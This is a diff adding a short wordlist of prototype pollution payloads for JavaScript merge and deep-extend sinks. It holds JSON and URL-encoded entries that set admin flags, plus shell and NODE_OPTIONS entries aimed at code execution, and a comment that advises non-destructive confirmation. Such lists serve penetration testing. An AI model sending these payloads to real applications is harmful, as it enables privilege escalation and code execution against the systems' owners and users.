@@ -1,0 +1,21 @@
+# Prototype pollution payloads — send as JSON body/param to a merge/deep-extend sink.
+# Confirm non-destructively (observe a polluting flag reflected in behaviour), never by
+# mutating a real object you cannot revert.
+
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"role":"admin"}}
+{"__proto__":{"admin":true}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+{"constructor":{"prototype":{"role":"admin"}}}
+{"__proto__":{"shell":"node"}}
+{"__proto__":{"env":{"NODE_OPTIONS":"--require /proc/self/environ"}}}
+
+# --- URL-encoded / nested key forms ---
+__proto__[isAdmin]=true
+constructor[prototype][isAdmin]=true
+__proto__.isAdmin=true
+{"a":{"__proto__":{"isAdmin":true}}}
+
+# --- merge-key pollution (lodash mergePath etc.) ---
+{"__proto__":{"polluted":"yes"}}
+{"constructor.prototype.polluted":"yes"}
